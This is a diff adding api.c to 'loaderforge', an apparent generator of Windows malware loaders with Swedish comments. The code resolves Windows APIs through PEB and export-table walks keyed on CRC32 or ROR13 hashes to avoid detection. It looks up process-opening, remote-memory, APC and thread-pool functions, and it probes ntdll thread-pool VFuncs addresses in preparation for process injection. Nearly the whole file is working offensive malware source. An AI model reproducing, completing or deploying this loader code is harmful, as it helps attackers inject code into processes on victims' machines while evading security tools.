@@ -1,0 +1,412 @@
+// loaderforge-genererad loader — api.c
+// Hash-resolver: PEB-walk (moduler) + export-tabell-walk (funktioner).
+// Hash-implementationen sätts in av builder vid platshållaren nedan och
+// speglar loaderforge.hasher exakt — annars löser loadern inga API:er.
+
+#include "api.h"
+#include <intrin.h>
+
+// C4152: funktionspekare tilldelas PVOID-fält i API-tabellen och stub-callbacks
+// casts till PVOID för APC-rutiner — medveten, standard inom maldev-kod.
+#pragma warning(disable: 4152)
+
+// ---------------------------------------------------------------------------
+// PEB/LDR-offsets (x64)
+// ---------------------------------------------------------------------------
+#define OFF_PEB_LDR                         0x18
+#define OFF_LDR_IN_LOAD_ORDER_MODULE_LIST   0x10
+#define OFF_LDR_ENTRY_DLL_BASE              0x30
+#define OFF_LDR_ENTRY_BASE_DLL_NAME         0x58
+
+// ---------------------------------------------------------------------------
+// Tpp*pCleanupGroupMemberVFuncs-offsets (x64 Win10/11, speglar referensens
+// InternalStructures.h): CGM.VFuncs = 0x08; TP_IO.CGM = 0x00;
+// TP_ALPC/TP_JOB.CGM = 0x48.
+// ---------------------------------------------------------------------------
+#define OFF_TP_IO_CGM_VFUNCS                0x08
+#define OFF_TP_ALPC_CGM_VFUNCS              0x50
+#define OFF_TP_JOB_CGM_VFUNCS               0x50
+
+API_IMPORTS g_Api = { 0 };
+
+PVOID g_pTppIopVFuncs   = NULL;
+PVOID g_pTppAlpcpVFuncs = NULL;
+PVOID g_pTppJobpVFuncs  = NULL;
+
+static HMODULE g_hNtdll = NULL;
+
+// >>> IMPL:crc32
+// CRC-32B — rad för rad spegling av referensens ApiStringHashing.c
+// (standard CRC-32/ISO-HDLC: init 0xFFFFFFFF, poly 0xEDB88320, final ~).
+// Identisk med Python-sidans loaderforge.hasher.crc32 / crc32_i.
+#define LT_CRC32B_INITIAL    0xFFFFFFFF
+#define LT_CRC32B_POLYNOMIAL 0xEDB88320
+
+UINT32 HashStringA(IN PCHAR pszString)
+{
+    UINT32 uHash = LT_CRC32B_INITIAL;
+    SIZE_T i;
+    INT    k;
+
+    for (i = 0; pszString[i]; i++)
+    {
+        uHash ^= (UINT32)((BYTE)pszString[i]);
+        for (k = 0; k < 8; k++)
+            uHash = (uHash >> 1) ^ (LT_CRC32B_POLYNOMIAL & (0 - (uHash & 1)));
+    }
+    return ~uHash;
+}
+
+// Case-insensitiv, lågbyte per wchar (ASCII-modulnamn) — speglar HashIStringCrc32bW.
+UINT32 HashBytesIW(IN PWCHAR pwszString, IN SIZE_T cchLen)
+{
+    UINT32 uHash = LT_CRC32B_INITIAL;
+    BYTE   bChar;
+    SIZE_T i;
+    INT    k;
+
+    for (i = 0; i < cchLen; i++)
+    {
+        bChar = (BYTE)(pwszString[i] & 0xFF);
+        if (bChar >= 'A' && bChar <= 'Z')
+            bChar += 0x20;
+        uHash ^= bChar;
+        for (k = 0; k < 8; k++)
+            uHash = (uHash >> 1) ^ (LT_CRC32B_POLYNOMIAL & (0 - (uHash & 1)));
+    }
+    return ~uHash;
+}
+// <<< IMPL:crc32
+
+// >>> IMPL:ror13
+// Klassisk ROR13-hash: hash = ror32(hash, 13) + ord(c) per tecken.
+// Identisk med Python-sidans loaderforge.hasher.ror13 / ror13_i.
+UINT32 HashStringA(IN PCHAR pszString)
+{
+    UINT32 uHash = 0;
+    SIZE_T i;
+
+    for (i = 0; pszString[i]; i++)
+        uHash = ((uHash >> 13) | (uHash << 19)) + (UINT32)((BYTE)pszString[i]);
+    return uHash;
+}
+
+UINT32 HashBytesIW(IN PWCHAR pwszString, IN SIZE_T cchLen)
+{
+    UINT32 uHash = 0;
+    BYTE   bChar;
+    SIZE_T i;
+
+    for (i = 0; i < cchLen; i++)
+    {
+        bChar = (BYTE)(pwszString[i] & 0xFF);
+        if (bChar >= 'A' && bChar <= 'Z')
+            bChar += 0x20;
+        uHash = ((uHash >> 13) | (uHash << 19)) + bChar;
+    }
+    return uHash;
+}
+// <<< IMPL:ror13
+
+{{HASH_IMPL}}
+
+// ---------------------------------------------------------------------------
+// PEB-walk: hitta modul via case-insensitiv hash av BaseDllName
+// ---------------------------------------------------------------------------
+static HMODULE FindModuleByHash(IN UINT32 uModuleHash)
+{
+    PBYTE       pPeb       = (PBYTE)__readgsqword(0x60);
+    PBYTE       pLdr       = *(PBYTE*)(pPeb + OFF_PEB_LDR);
+    PLIST_ENTRY pListHead  = (PLIST_ENTRY)(pLdr + OFF_LDR_IN_LOAD_ORDER_MODULE_LIST);
+    PLIST_ENTRY pEntry     = pListHead->Flink;
+
+    while (pEntry != pListHead)
+    {
+        PBYTE   pEntryBase = (PBYTE)pEntry;
+        HMODULE hModule    = *(HMODULE*)(pEntryBase + OFF_LDR_ENTRY_DLL_BASE);
+        USHORT  uNameLen   = *(USHORT*)(pEntryBase + OFF_LDR_ENTRY_BASE_DLL_NAME);
+        PWSTR   pwszName   = *(PWSTR*)(pEntryBase + OFF_LDR_ENTRY_BASE_DLL_NAME + sizeof(ULONGLONG));
+
+        if (hModule && pwszName && uNameLen)
+        {
+            if (HashBytesIW(pwszName, uNameLen / sizeof(WCHAR)) == uModuleHash)
+                return hModule;
+        }
+
+        pEntry = pEntry->Flink;
+    }
+
+    return NULL;
+}
+
+// ---------------------------------------------------------------------------
+// Export-tabell-walk: hitta export via case-sensitiv hash av exportnamnet
+// ---------------------------------------------------------------------------
+static PVOID FindExportByHash(IN HMODULE hModule, IN UINT32 uExportHash)
+{
+    PIMAGE_DOS_HEADER       pDos     = (PIMAGE_DOS_HEADER)hModule;
+    PIMAGE_NT_HEADERS       pNt      = (PIMAGE_NT_HEADERS)((PBYTE)hModule + pDos->e_lfanew);
+    DWORD                   dwExpRva = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    PIMAGE_EXPORT_DIRECTORY pExport  = NULL;
+    PDWORD                  pdwNames = NULL;
+    DWORD                   i        = 0;
+
+    if (!dwExpRva)
+        return NULL;
+
+    pExport  = (PIMAGE_EXPORT_DIRECTORY)((PBYTE)hModule + dwExpRva);
+    pdwNames = (PDWORD)((PBYTE)hModule + pExport->AddressOfNames);
+
+    for (i = 0; i < pExport->NumberOfNames; i++)
+    {
+        PCHAR  pName    = (PCHAR)((PBYTE)hModule + pdwNames[i]);
+        PWORD  pwOrd    = (PWORD)((PBYTE)hModule + pExport->AddressOfNameOrdinals);
+        PDWORD pdwFuncs = (PDWORD)((PBYTE)hModule + pExport->AddressOfFunctions);
+
+        if (HashStringA(pName) == uExportHash)
+            return (PVOID)((PBYTE)hModule + pdwFuncs[pwOrd[i]]);
+    }
+
+    return NULL;
+}
+
+// ---------------------------------------------------------------------------
+// API-resolution
+// ---------------------------------------------------------------------------
+#define RESOLVE(MODULE, FIELD, HASH)                                        \
+    do {                                                                    \
+        g_Api.FIELD = FindExportByHash((MODULE), (HASH));                   \
+        if (!g_Api.FIELD)                                                   \
+            return FALSE;                                                   \
+    } while (0)
+
+BOOL ResolveApi(VOID)
+{
+    HMODULE hK32   = FindModuleByHash(API_HASH_KERNEL32DLL);
+    HMODULE hNtdll = FindModuleByHash(API_HASH_NTDLLDLL);
+
+    if (!hK32 || !hNtdll)
+        return FALSE;
+
+    // ntdll: process/tråd/handle
+    RESOLVE(hNtdll, pNtOpenProcess,                   API_HASH_NTOPENPROCESS);
+    RESOLVE(hNtdll, pNtOpenThread,                    API_HASH_NTOPENTHREAD);
+    RESOLVE(hNtdll, pNtClose,                         API_HASH_NTCLOSE);
+    RESOLVE(hNtdll, pNtDuplicateObject,               API_HASH_NTDUPLICATEOBJECT);
+    // ntdll: systeminformation
+    RESOLVE(hNtdll, pNtQuerySystemInformation,        API_HASH_NTQUERYSYSTEMINFORMATION);
+    RESOLVE(hNtdll, pNtQueryInformationThread,        API_HASH_NTQUERYINFORMATIONTHREAD);
+    RESOLVE(hNtdll, pNtQueryInformationWorkerFactory, API_HASH_NTQUERYINFORMATIONWORKERFACTORY);
+    // ntdll: minne + APC-kedjor
+    RESOLVE(hNtdll, pNtReadVirtualMemory,             API_HASH_NTREADVIRTUALMEMORY);
+    RESOLVE(hNtdll, pNtQueueApcThread,                API_HASH_NTQUEUEAPCTHREAD);
+    RESOLVE(hNtdll, pNtAlertThread,                   API_HASH_NTALERTTHREAD);
+    RESOLVE(hNtdll, pNtSetInformationThread,          API_HASH_NTSETINFORMATIONTHREAD);
+    // ntdll: synkronisering + trigger
+    RESOLVE(hNtdll, pNtCreateEvent,                   API_HASH_NTCREATEEVENT);
+    RESOLVE(hNtdll, pNtSetEvent,                      API_HASH_NTSETEVENT);
+    RESOLVE(hNtdll, pNtWaitForSingleObject,           API_HASH_NTWAITFORSINGLEOBJECT);
+    RESOLVE(hNtdll, pNtSetIoCompletion,               API_HASH_NTSETIOCOMPLETION);
+    // ntdll: VFuncs-probing-objekt
+    RESOLVE(hNtdll, pNtCreateNamedPipeFile,           API_HASH_NTCREATENAMEDPIPEFILE);
+    RESOLVE(hNtdll, pNtAlpcCreatePort,                API_HASH_NTALPCCREATEPORT);
+    RESOLVE(hNtdll, pNtCreateJobObject,               API_HASH_NTCREATEJOBOBJECT);
+    // ntdll: Rtl-hjälpare
+    RESOLVE(hNtdll, pRtlFillMemory,                   API_HASH_RTLFILLMEMORY);
+    RESOLVE(hNtdll, pRtlMoveMemory,                   API_HASH_RTLMOVEMEMORY);
+    RESOLVE(hNtdll, pRtlInitUnicodeString,            API_HASH_RTLINITUNICODESTRING);
+    // ntdll: Tp-allokatorer
+    RESOLVE(hNtdll, pTpAllocIoCompletion,             API_HASH_TPALLOCIOCOMPLETION);
+    RESOLVE(hNtdll, pTpAllocAlpcCompletion,           API_HASH_TPALLOCALPCCOMPLETION);
+    RESOLVE(hNtdll, pTpAllocJobNotification,          API_HASH_TPALLOCJOBNOTIFICATION);
+    RESOLVE(hNtdll, pTpReleaseIoCompletion,           API_HASH_TPRELEASEIOCOMPLETION);
+    RESOLVE(hNtdll, pTpReleaseAlpcCompletion,         API_HASH_TPRELEASEALPCCOMPLETION);
+    RESOLVE(hNtdll, pTpReleaseJobNotification,        API_HASH_TPRELEASEJOBNOTIFICATION);
+    // kernel32: process/tråd-enumeration
+    RESOLVE(hK32,   pCreateToolhelp32Snapshot,        API_HASH_CREATETOOLHELP32SNAPSHOT);
+    RESOLVE(hK32,   pProcess32FirstW,                 API_HASH_PROCESS32FIRSTW);
+    RESOLVE(hK32,   pProcess32NextW,                  API_HASH_PROCESS32NEXTW);
+    RESOLVE(hK32,   pThread32First,                   API_HASH_THREAD32FIRST);
+    RESOLVE(hK32,   pThread32Next,                    API_HASH_THREAD32NEXT);
+    // kernel32: TNC APC-rutin
+    RESOLVE(hK32,   pGetThreadDescription,            API_HASH_GETTHREADDESCRIPTION);
+    // kernel32: heap
+    RESOLVE(hK32,   pGetProcessHeap,                  API_HASH_GETPROCESSHEAP);
+    RESOLVE(hK32,   pHeapAlloc,                       API_HASH_HEAPALLOC);
+    RESOLVE(hK32,   pHeapFree,                        API_HASH_HEAPFREE);
+    // kernel32: fjärrminne (RW -> RX)
+    RESOLVE(hK32,   pVirtualAllocEx,                  API_HASH_VIRTUALALLOCEX);
+    RESOLVE(hK32,   pVirtualProtectEx,                API_HASH_VIRTUALPROTECTEX);
+    RESOLVE(hK32,   pVirtualFreeEx,                   API_HASH_VIRTUALFREEEX);
+
+    return TRUE;
+}
+
+#undef RESOLVE
+
+// ---------------------------------------------------------------------------
+// Tpp*pCleanupGroupMemberVFuncs-probing (speglar referensens
+// TppVFuncsResolver.c): skapa en engångs-TP_*-instans i den egna processen,
+// läs CleanupGroupMember.VFuncs (bygg-specifikt värde) och subtrahera
+// ntdll-basen. Stub-callbacks anropas aldrig.
+// ---------------------------------------------------------------------------
+
+static VOID NTAPI StubIoCompletion(PTP_CALLBACK_INSTANCE Instance, PVOID Context,
+                                   PVOID Overlapped, ULONG IoResult,
+                                   ULONG_PTR NumberOfBytesTransferred, PTP_IO Io)
+{
+    UNREFERENCED_PARAMETER(Instance);
+    UNREFERENCED_PARAMETER(Context);
+    UNREFERENCED_PARAMETER(Overlapped);
+    UNREFERENCED_PARAMETER(IoResult);
+    UNREFERENCED_PARAMETER(NumberOfBytesTransferred);
+    UNREFERENCED_PARAMETER(Io);
+}
+
+static VOID NTAPI StubAlpcCompletion(PTP_CALLBACK_INSTANCE Instance, PVOID Context, PVOID Alpc)
+{
+    UNREFERENCED_PARAMETER(Instance);
+    UNREFERENCED_PARAMETER(Context);
+    UNREFERENCED_PARAMETER(Alpc);
+}
+
+static VOID NTAPI StubJobNotification(PTP_CALLBACK_INSTANCE Instance, PVOID Context,
+                                      HANDLE Job, ULONG JobNotification, ULONG_PTR Data)
+{
+    UNREFERENCED_PARAMETER(Instance);
+    UNREFERENCED_PARAMETER(Context);
+    UNREFERENCED_PARAMETER(Job);
+    UNREFERENCED_PARAMETER(JobNotification);
+    UNREFERENCED_PARAMETER(Data);
+}
+
+static DWORD ProbeIopVFuncsRva(VOID)
+{
+    HANDLE            hPipe         = NULL;
+    PTP_IO            pTpIo         = NULL;
+    PVOID             pVFuncs       = NULL;
+    DWORD             dwRva         = 0;
+    NTSTATUS          ntStatus;
+    UNICODE_STRING    usPipeName;
+    OBJECT_ATTRIBUTES ObjAttr;
+    IO_STATUS_BLOCK   IoStatusBlock = { 0 };
+    LARGE_INTEGER     liTimeout;
+
+    g_Api.pRtlInitUnicodeString(&usPipeName, L"\\??\\pipe\\LT-TppProbe-IO");
+    LT_INIT_OBJ_ATTR(&ObjAttr, &usPipeName, LT_OBJ_CASE_INSENSITIVE, NULL);
+    liTimeout.QuadPart = -500000;   // 50 ms
+
+    ntStatus = g_Api.pNtCreateNamedPipeFile(&hPipe,
+        GENERIC_READ | GENERIC_WRITE | FILE_READ_ATTRIBUTES | FILE_WRITE_ATTRIBUTES,
+        &ObjAttr, &IoStatusBlock,
+        FILE_SHARE_READ | FILE_SHARE_WRITE,
+        LT_FILE_CREATE,
+        0,
+        LT_FILE_PIPE_BYTE_STREAM_TYPE,
+        LT_FILE_PIPE_BYTE_STREAM_MODE,
+        LT_FILE_PIPE_QUEUE_OPERATION,
+        1, 0, 0, &liTimeout);
+    if (!NT_SUCCESS(ntStatus) || !hPipe)
+        return 0;
+
+    ntStatus = g_Api.pTpAllocIoCompletion(&pTpIo, hPipe, (PVOID)StubIoCompletion, NULL, NULL);
+    if (!NT_SUCCESS(ntStatus) || !pTpIo)
+        goto _END;
+
+    pVFuncs = *(PVOID*)((PBYTE)pTpIo + OFF_TP_IO_CGM_VFUNCS);
+    if (pVFuncs && (PBYTE)pVFuncs >= (PBYTE)g_hNtdll)
+        dwRva = (DWORD)((PBYTE)pVFuncs - (PBYTE)g_hNtdll);
+
+_END:
+    if (pTpIo)
+        g_Api.pTpReleaseIoCompletion(pTpIo);
+    if (hPipe)
+        g_Api.pNtClose(hPipe);
+    return dwRva;
+}
+
+static DWORD ProbeAlpcpVFuncsRva(VOID)
+{
+    HANDLE            hPort   = NULL;
+    PVOID             pTpAlpc = NULL;
+    PVOID             pVFuncs = NULL;
+    DWORD             dwRva   = 0;
+    NTSTATUS          ntStatus;
+    OBJECT_ATTRIBUTES ObjAttr;
+
+    LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);   // namnlös port
+
+    ntStatus = g_Api.pNtAlpcCreatePort(&hPort, &ObjAttr, NULL);
+    if (!NT_SUCCESS(ntStatus) || !hPort)
+        return 0;
+
+    ntStatus = g_Api.pTpAllocAlpcCompletion(&pTpAlpc, hPort, (PVOID)StubAlpcCompletion, NULL, NULL);
+    if (!NT_SUCCESS(ntStatus) || !pTpAlpc)
+        goto _END;
+
+    pVFuncs = *(PVOID*)((PBYTE)pTpAlpc + OFF_TP_ALPC_CGM_VFUNCS);
+    if (pVFuncs && (PBYTE)pVFuncs >= (PBYTE)g_hNtdll)
+        dwRva = (DWORD)((PBYTE)pVFuncs - (PBYTE)g_hNtdll);
+
+_END:
+    if (pTpAlpc)
+        g_Api.pTpReleaseAlpcCompletion(pTpAlpc);
+    if (hPort)
+        g_Api.pNtClose(hPort);
+    return dwRva;
+}
+
+static DWORD ProbeJobpVFuncsRva(VOID)
+{
+    HANDLE            hJob   = NULL;
+    PVOID             pTpJob = NULL;
+    PVOID             pVFuncs = NULL;
+    DWORD             dwRva  = 0;
+    NTSTATUS          ntStatus;
+    OBJECT_ATTRIBUTES ObjAttr;
+
+    LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);   // namnlöst job-objekt
+
+    ntStatus = g_Api.pNtCreateJobObject(&hJob, JOB_OBJECT_ALL_ACCESS, &ObjAttr);
+    if (!NT_SUCCESS(ntStatus) || !hJob)
+        return 0;
+
+    ntStatus = g_Api.pTpAllocJobNotification(&pTpJob, hJob, (PVOID)StubJobNotification, NULL, NULL);
+    if (!NT_SUCCESS(ntStatus) || !pTpJob)
+        goto _END;
+
+    pVFuncs = *(PVOID*)((PBYTE)pTpJob + OFF_TP_JOB_CGM_VFUNCS);
+    if (pVFuncs && (PBYTE)pVFuncs >= (PBYTE)g_hNtdll)
+        dwRva = (DWORD)((PBYTE)pVFuncs - (PBYTE)g_hNtdll);
+
+_END:
+    if (pTpJob)
+        g_Api.pTpReleaseJobNotification(pTpJob);
+    if (hJob)
+        g_Api.pNtClose(hJob);
+    return dwRva;
+}
+
+BOOL ProbeTppVFuncs(VOID)
+{
+    DWORD dwIoRva   = 0;
+    DWORD dwAlpcRva = 0;
+    DWORD dwJobRva  = 0;
+
+    g_hNtdll = FindModuleByHash(API_HASH_NTDLLDLL);
+    if (!g_hNtdll)
+        return FALSE;
+
+    dwIoRva   = ProbeIopVFuncsRva();
+    dwAlpcRva = ProbeAlpcpVFuncsRva();
+    dwJobRva  = ProbeJobpVFuncsRva();
+
+    if (!dwIoRva || !dwAlpcRva || !dwJobRva)
+        return FALSE;
+
+    g_pTppIopVFuncs   = (PVOID)((PBYTE)g_hNtdll + dwIoRva);
+    g_pTppAlpcpVFuncs = (PVOID)((PBYTE)g_hNtdll + dwAlpcRva);
+    g_pTppJobpVFuncs  = (PVOID)((PBYTE)g_hNtdll + dwJobRva);
+
+    return TRUE;
+}
